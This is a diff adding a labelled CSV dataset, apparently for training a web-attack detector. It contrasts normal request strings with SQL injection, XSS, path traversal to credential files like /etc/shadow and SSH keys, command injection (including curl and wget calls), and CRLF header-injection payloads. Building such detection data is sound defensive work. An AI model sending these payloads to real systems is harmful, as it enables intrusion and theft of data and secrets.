@@ -1,0 +1,287 @@
+payload,text,label,category
+, / get,0,normal
+1,1 /products get,0,normal
+electronics,electronics /products get,0,normal
+price,price /products get,0,normal
+mobile,mobile /search get,0,normal
+wireless headphones,wireless headphones /search get,0,normal
+102,102 /profile get,0,normal
+12 2026,12 2026 /api/reports get,0,normal
+technology,technology /news get,0,normal
+2,2 /blog get,0,normal
+coimbatore,coimbatore /events get,0,normal
+chennai,chennai /weather get,0,normal
+it,it /courses get,0,normal
+7,7 /students get,0,normal
+development,development /employees get,0,normal
+pdf,pdf /files get,0,normal
+jpg,jpg /images get,0,normal
+phone 5000 20000,phone 5000 20000 /products get,0,normal
+college management system,college management system /search get,0,normal
+security,security /account get,0,normal
+2026-01-01 2026-12-31,2026-01-01 2026-12-31 /transactions get,0,normal
+10 0,10 0 /api/orders get,0,normal
+true,true /api/users get,0,normal
+101,101 /api/reviews get,0,normal
+25,25 /api/comments get,0,normal
+2026-12-08,2026-12-08 /api/bookings get,0,normal
+books 2,books 2 /products get,0,normal
+wireless mouse,wireless mouse /search get,0,normal
+completed,completed /orders get,0,normal
+price asc,price asc /api/products get,0,normal
+20,20 /api/users get,0,normal
+overview,overview /profile get,0,normal
+privacy,privacy /settings get,0,normal
+2026 11,2026 11 /reports get,0,normal
+it 4,it 4 /students get,0,normal
+computer-science,computer-science /courses get,0,normal
+100 5000,100 5000 /products get,0,normal
+5,5 /api/reviews get,0,normal
+15,15 /api/comments get,0,normal
+10,10 /api/messages get,0,normal
+' or '1'='1,' or '1'='1 / get,1,sqli
+' or '1'='1' --,' or '1'='1' -- /home get,1,sqli
+' or '1'='1' #,' or '1'='1' # /login get,1,sqli
+' or 1=1 --,' or 1=1 -- /register get,1,sqli
+""" or 1=1 --",""" or 1=1 -- /about get",1,sqli
+' or 'a'='a,' or 'a'='a /contact get,1,sqli
+admin' --,admin' -- /products get,1,sqli
+admin' #,admin' # /products get,1,sqli
+' or 1=1 limit 1 --,' or 1=1 limit 1 -- /products get,1,sqli
+') or ('1'='1,') or ('1'='1 /products get,1,sqli
+""" or """"=""",""" or """"="" /search get",1,sqli
+' or 1=1 /*,' or 1=1 /* /search get,1,sqli
+1 or 1=1,1 or 1=1 /profile get,1,sqli
+1 and 1=1,1 and 1=1 /profile get,1,sqli
+1 and 1=2,1 and 1=2 /orders get,1,sqli
+1' and '1'='1,1' and '1'='1 /cart get,1,sqli
+1' and '1'='2,1' and '1'='2 /checkout get,1,sqli
+' union select null --,' union select null -- /dashboard get,1,sqli
+"' union select username,password from users --","' union select username,password from users -- /settings get",1,sqli
+"' union select 1,2,3 --","' union select 1,2,3 -- /help get",1,sqli
+"' union all select null,null --","' union all select null,null -- /login post",1,sqli
+"1 union select database(),user(),version() --","1 union select database(),user(),version() -- /register post",1,sqli
+' union select table_name from information_schema.tables --,' union select table_name from information_schema.tables -- /login post,1,sqli
+' union select column_name from information_schema.columns --,' union select column_name from information_schema.columns -- /search post,1,sqli
+"' and extractvalue(1,concat(0x7e,version())) --","' and extractvalue(1,concat(0x7e,version())) -- /contact post",1,sqli
+"' and updatexml(1,concat(0x7e,database()),1) --","' and updatexml(1,concat(0x7e,database()),1) -- /profile post",1,sqli
+' and (select count(*) from users)>0 --,' and (select count(*) from users)>0 -- /cart/add post,1,sqli
+' and sleep(5) --,' and sleep(5) -- /checkout post,1,sqli
+' or sleep(5) --,' or sleep(5) -- /api/login post,1,sqli
+1 and sleep(5),1 and sleep(5) /api/register post,1,sqli
+'; waitfor delay '0:0:5' --,'; waitfor delay '0:0:5' -- /api/search post,1,sqli
+1; select sleep(5) --,1; select sleep(5) -- /api/products post,1,sqli
+"' and benchmark(5000000,md5(1)) --","' and benchmark(5000000,md5(1)) -- /api/profile post",1,sqli
+' or 1=1#,' or 1=1# /api/cart post,1,sqli
+' union select null--,' union select null-- /api/contact post,1,sqli
+' or 1=1,' or 1=1 /api/users get,1,sqli
+' and sleep(5)--,' and sleep(5)-- /api/products/101 get,1,sqli
+'; select sleep(5)--,'; select sleep(5)-- /api/categories get,1,sqli
+' union all select null--,' union all select null-- /api/notifications get,1,sqli
+' and 1=2--,' and 1=2-- /api/settings get,1,sqli
+1' order by 1--,1' order by 1-- /news get,1,sqli
+1' order by 2--,1' order by 2-- /blog get,1,sqli
+1' order by 3--,1' order by 3-- /events get,1,sqli
+1' group by 1--,1' group by 1-- /weather get,1,sqli
+' having 1=1 --,' having 1=1 -- /courses get,1,sqli
+' and exists(select 1 from users) --,' and exists(select 1 from users) -- /students get,1,sqli
+' or exists(select * from accounts) --,' or exists(select * from accounts) -- /employees get,1,sqli
+"' and substring(version(),1,1)='5' --","' and substring(version(),1,1)='5' -- /files get",1,sqli
+"' and ascii(substring(database(),1,1))>64 --","' and ascii(substring(database(),1,1))>64 -- /images get",1,sqli
+1; select * from users --,1; select * from users -- /api/status get,1,sqli
+"1' union select null,null,null--","1' union select null,null,null-- /api/health get",1,sqli
+"') union select null,null--","') union select null,null-- /api/version get",1,sqli
+' or 1=1 limit 1 offset 0 --,' or 1=1 limit 1 offset 0 -- /api/public/info get,1,sqli
+' and 1=(select 1) --,' and 1=(select 1) -- /api/feedback post,1,sqli
+' or (select count(*) from users)>0 --,' or (select count(*) from users)>0 -- /api/preferences post,1,sqli
+<script>alert(1)</script>,<script>alert(1)</script> /api/subscribe post,1,xss
+<script>alert('xss')</script>,<script>alert('xss')</script> /api/logout post,1,xss
+<script>confirm(1)</script>,<script>confirm(1)</script> /api/users/102 put,1,xss
+<script>prompt(1)</script>,<script>prompt(1)</script> /api/profile patch,1,xss
+<script>alert(document.domain)</script>,<script>alert(document.domain)</script> /api/cart/items/101 delete,1,xss
+<script>alert(document.cookie)</script>,<script>alert(document.cookie)</script> /products get,1,xss
+<script src=https://example.invalid/xss.js></script>,<script src=https://example.invalid/xss.js></script> /account get,1,xss
+<img src=x onerror=alert(1)>,<img src=x onerror=alert(1)> /transactions get,1,xss
+"<img src=x onerror=""alert(1)"">","<img src=x onerror=""alert(1)""> /api/orders get",1,xss
+<img src=x onerror=confirm(1)>,<img src=x onerror=confirm(1)> /api/users get,1,xss
+<img src=x onerror=prompt(1)>,<img src=x onerror=prompt(1)> /api/products get,1,xss
+<svg onload=alert(1)>,<svg onload=alert(1)> /api/reviews get,1,xss
+"<svg onload=""alert(1)"">","<svg onload=""alert(1)""> /api/comments get",1,xss
+<svg><script>alert(1)</script></svg>,<svg><script>alert(1)</script></svg> /api/bookings get,1,xss
+<body onload=alert(1)>,<body onload=alert(1)> /home get,1,xss
+<input onfocus=alert(1) autofocus>,<input onfocus=alert(1) autofocus> /products get,1,xss
+<input onmouseover=alert(1)>,<input onmouseover=alert(1)> /search get,1,xss
+<button onclick=alert(1)>click</button>,<button onclick=alert(1)>click</button> /users/105 get,1,xss
+<div onmouseover=alert(1)>test</div>,<div onmouseover=alert(1)>test</div> /orders get,1,xss
+"<iframe src=""javascript:alert(1)""></iframe>","<iframe src=""javascript:alert(1)""></iframe> /api/products get",1,xss
+"<a href=""javascript:alert(1)"">click</a>","<a href=""javascript:alert(1)"">click</a> /api/users get",1,xss
+"<a href=""javascript:confirm(1)"">open</a>","<a href=""javascript:confirm(1)"">open</a> /api/notifications get",1,xss
+<details open ontoggle=alert(1)>,<details open ontoggle=alert(1)> /profile get,1,xss
+<video><source onerror=alert(1)>,<video><source onerror=alert(1)> /settings get,1,xss
+<audio src=x onerror=alert(1)>,<audio src=x onerror=alert(1)> /login post,1,xss
+<marquee onstart=alert(1)>,<marquee onstart=alert(1)> /register post,1,xss
+"<math><mtext><table><mglyph><style><!--</style><img title=""--><img src=x onerror=alert(1)>"">","<math><mtext><table><mglyph><style><!--</style><img title=""--><img src=x onerror=alert(1)>""> /contact post",1,xss
+<svg><a><animate attributename=href values=javascript:alert(1) /><text>click</text></a></svg>,<svg><a><animate attributename=href values=javascript:alert(1) /><text>click</text></a></svg> /search post,1,xss
+<scr<script>ipt>alert(1)</scr</script>ipt>,<scr<script>ipt>alert(1)</scr</script>ipt> /api/login post,1,xss
+<svg/onload=alert(1)>,<svg/onload=alert(1)> /api/settings patch,1,xss
+<img/src=x/onerror=alert(1)>,<img/src=x/onerror=alert(1)> /api/cart/items/105 delete,1,xss
+"<iframe srcdoc=""<script>alert(1)</script>""></iframe>","<iframe srcdoc=""<script>alert(1)</script>""></iframe> /api/wishlist/items/205 delete",1,xss
+"<object data=""javascript:alert(1)""></object>","<object data=""javascript:alert(1)""></object> /assets/css/style.css get",1,xss
+"<embed src=""javascript:alert(1)"">","<embed src=""javascript:alert(1)""> /assets/images/logo.png get",1,xss
+"<form action=""javascript:alert(1)""><input type=submit></form>","<form action=""javascript:alert(1)""><input type=submit></form> /favicon.ico get",1,xss
+<isindex action=javascript:alert(1) type=image>,<isindex action=javascript:alert(1) type=image> /reports get,1,xss
+<video autoplay oncanplay=alert(1)>,<video autoplay oncanplay=alert(1)> /students get,1,xss
+<audio autoplay oncanplay=alert(1)>,<audio autoplay oncanplay=alert(1)> /courses get,1,xss
+<select onfocus=alert(1) autofocus>,<select onfocus=alert(1) autofocus> /employees get,1,xss
+<textarea onfocus=alert(1) autofocus></textarea>,<textarea onfocus=alert(1) autofocus></textarea> /products get,1,xss
+<keygen onfocus=alert(1) autofocus>,<keygen onfocus=alert(1) autofocus> /api/reviews get,1,xss
+"<base href=""javascript:alert(1)//"">","<base href=""javascript:alert(1)//""> /api/payment post",1,xss
+"<link rel=stylesheet href=""javascript:alert(1)"">","<link rel=stylesheet href=""javascript:alert(1)""> /api/comments get",1,xss
+<style>@import 'javascript:alert(1)';</style>,<style>@import 'javascript:alert(1)';</style> /api/messages get,1,xss
+../../etc/passwd,../../etc/passwd /api/profile post,1,path_traversal
+../../../etc/passwd,../../../etc/passwd /api/search post,1,path_traversal
+../../../../etc/passwd,../../../../etc/passwd / get,1,path_traversal
+../../etc/hosts,../../etc/hosts /home get,1,path_traversal
+../../../etc/hosts,../../../etc/hosts /login get,1,path_traversal
+../../../../etc/shadow,../../../../etc/shadow /register get,1,path_traversal
+../etc/passwd,../etc/passwd /about get,1,path_traversal
+....//....//etc/passwd,....//....//etc/passwd /contact get,1,path_traversal
+..\..\windows\win.ini,..\..\windows\win.ini /search get,1,path_traversal
+../../windows/win.ini,../../windows/win.ini /profile get,1,path_traversal
+../../../windows/system.ini,../../../windows/system.ini /orders get,1,path_traversal
+/etc/passwd,/etc/passwd /cart get,1,path_traversal
+/etc/shadow,/etc/shadow /checkout get,1,path_traversal
+/var/log/auth.log,/var/log/auth.log /dashboard get,1,path_traversal
+../../var/log/system.log,../../var/log/system.log /settings get,1,path_traversal
+../../proc/self/environ,../../proc/self/environ /help get,1,path_traversal
+../../../../boot.ini,../../../../boot.ini /login post,1,path_traversal
+../config/database.yml,../config/database.yml /register post,1,path_traversal
+../../app/config/secrets.yml,../../app/config/secrets.yml /login post,1,path_traversal
+../../.env,../../.env /search post,1,path_traversal
+../../../home/user/.ssh/id_rsa,../../../home/user/.ssh/id_rsa /contact post,1,path_traversal
+../../../config.json,../../../config.json /profile post,1,path_traversal
+....\/....\/etc/passwd,....\/....\/etc/passwd /checkout post,1,path_traversal
+..;/..;/etc/passwd,..;/..;/etc/passwd /api/login post,1,path_traversal
+../../../,../../../ /api/register post,1,path_traversal
+../../../../etc/hostname,../../../../etc/hostname /api/search post,1,path_traversal
+../../../etc/group,../../../etc/group /api/products post,1,path_traversal
+../../../../var/log/syslog,../../../../var/log/syslog /api/profile post,1,path_traversal
+../../../../var/log/nginx/access.log,../../../../var/log/nginx/access.log /api/cart post,1,path_traversal
+../../../../root/.bash_history,../../../../root/.bash_history /api/orders post,1,path_traversal
+../../../../home/user/.profile,../../../../home/user/.profile /api/contact post,1,path_traversal
+../../var/log,../../var/log /api/products/101 get,1,path_traversal
+..\..\..\windows\system.ini,..\..\..\windows\system.ini /api/orders/205 get,1,path_traversal
+..��..��etc��passwd,..��..��etc��passwd /api/notifications get,1,path_traversal
+/..;/..;/etc/passwd,/..;/..;/etc/passwd /api/reports get,1,path_traversal
+....//....//....//etc/passwd,....//....//....//etc/passwd /news get,1,path_traversal
+..////..////etc/passwd,..////..////etc/passwd /blog get,1,path_traversal
+../../../../etc/issue,../../../../etc/issue /events get,1,path_traversal
+../../../../etc/os-release,../../../../etc/os-release /weather get,1,path_traversal
+../../../../usr/local/etc/passwd,../../../../usr/local/etc/passwd /courses get,1,path_traversal
+; ls,; ls /students get,1,command_injection
+| ls,| ls /employees get,1,command_injection
+&& whoami,&& whoami /files get,1,command_injection
+|| whoami,|| whoami /images get,1,command_injection
+; id,; id /api/status get,1,command_injection
+; pwd,; pwd /api/health get,1,command_injection
+; uname -a,; uname -a /api/version get,1,command_injection
+; cat /etc/passwd,; cat /etc/passwd /api/public/info get,1,command_injection
+& whoami,& whoami /api/feedback post,1,command_injection
+| whoami,| whoami /api/preferences post,1,command_injection
+; ping -c 1 example.com,; ping -c 1 example.com /api/subscribe post,1,command_injection
+$(whoami),$(whoami) /api/logout post,1,command_injection
+`whoami`,`whoami` /api/users/102 put,1,command_injection
+$(id),$(id) /api/profile patch,1,command_injection
+`id`,`id` /api/cart/items/101 delete,1,command_injection
+; sleep 5,; sleep 5 /products get,1,command_injection
+&& sleep 5,&& sleep 5 /search get,1,command_injection
+| sleep 5,| sleep 5 /account get,1,command_injection
+; curl https://example.com,; curl https://example.com /transactions get,1,command_injection
+; wget https://example.com/file,; wget https://example.com/file /api/orders get,1,command_injection
+; whoami,; whoami /api/users get,1,command_injection
+&& id,&& id /products get,1,command_injection
+127.0.0.1; whoami,127.0.0.1; whoami /orders get,1,command_injection
+test && id,test && id /api/products get,1,command_injection
+hello | uname,hello | uname /api/users get,1,command_injection
+; echo test,; echo test /api/notifications get,1,command_injection
+&& echo test,&& echo test /profile get,1,command_injection
+|| echo test,|| echo test /settings get,1,command_injection
+| cat /etc/hosts,| cat /etc/hosts /login post,1,command_injection
+; date,; date /register post,1,command_injection
+; hostname,; hostname /contact post,1,command_injection
+; printenv,; printenv /search post,1,command_injection
+$(hostname),$(hostname) /api/login post,1,command_injection
+$(date),$(date) /api/users post,1,command_injection
+`hostname`,`hostname` /api/products post,1,command_injection
+`date`,`date` /api/orders post,1,command_injection
+; ls -la,; ls -la /api/feedback post,1,command_injection
+&& cat /etc/hosts,&& cat /etc/hosts /api/preferences post,1,command_injection
+|| cat /etc/hosts,|| cat /etc/hosts /api/users/105 put,1,command_injection
+; id -u,; id -u /api/profile put,1,command_injection
+; id -g,; id -g /api/users/105 patch,1,command_injection
+${path},${path} /students get,1,command_injection
+${home},${home} /courses get,1,command_injection
+; echo $path,; echo $path /employees get,1,command_injection
+&& echo $home,&& echo $home /products get,1,command_injection
+127.0.0.1 | hostname,127.0.0.1 | hostname /api/reviews get,1,command_injection
+test; date,test; date /api/payment post,1,command_injection
+"/%
+0aset-cookie:crlf=injection","/%
+0aset-cookie:crlf=injection /api/comments get",1,crlf
+"/
+set-cookie:crlf=injection","/
+set-cookie:crlf=injection /api/messages get",1,crlf
+"/
+set-cookie:crlf=injection","/
+set-cookie:crlf=injection /api/profile post",1,crlf
+"/set-cookie:crlf=injection","/set-cookie:crlf=injection /api/search post",1,crlf
+"/#
+set-cookie:crlf=injection","/#
+set-cookie:crlf=injection / get",1,crlf
+"/#
+set-cookie:crlf=injection","/#
+set-cookie:crlf=injection /home get",1,crlf
+"/#set-cookie:crlf=injection","/#set-cookie:crlf=injection /login get",1,crlf
+"/../
+set-cookie:crlf=injection","/../
+set-cookie:crlf=injection /products get",1,crlf
+"//..
+set-cookie:crlf=injection","//..
+set-cookie:crlf=injection /products get",1,crlf
+"/?
+set-cookie:crlf=injection","/?
+set-cookie:crlf=injection /search get",1,crlf
+"/?set-cookie:crlf=injection","/?set-cookie:crlf=injection /search get",1,crlf
+"/
+set-cookie:crlf=injection/
+location:https://example.com","/
+set-cookie:crlf=injection/
+location:https://example.com /profile get",1,crlf
+"/
+x-test:injected","/
+x-test:injected /profile get",1,crlf
+"/
+content-type:text/html","/
+content-type:text/html /orders get",1,crlf
+"/
+x-test:injected","/
+x-test:injected /cart get",1,crlf
+"/x-test:injected","/x-test:injected /checkout get",1,crlf
+"/
+cache-control:no-cache","/
+cache-control:no-cache /dashboard get",1,crlf
+"/
+set-cookie:session=test","/
+set-cookie:session=test /settings get",1,crlf
+"/
+set-cookie:admin=true","/
+set-cookie:admin=true /help get",1,crlf
+"/
+x-forwarded-for:127.0.0.1","/
+x-forwarded-for:127.0.0.1 /cart/add post",1,crlf
+"/
+content-length:0","/
+content-length:0 /checkout post",1,crlf
+"/
+x-injected:yes","/
+x-injected:yes /api/login post",1,crlf
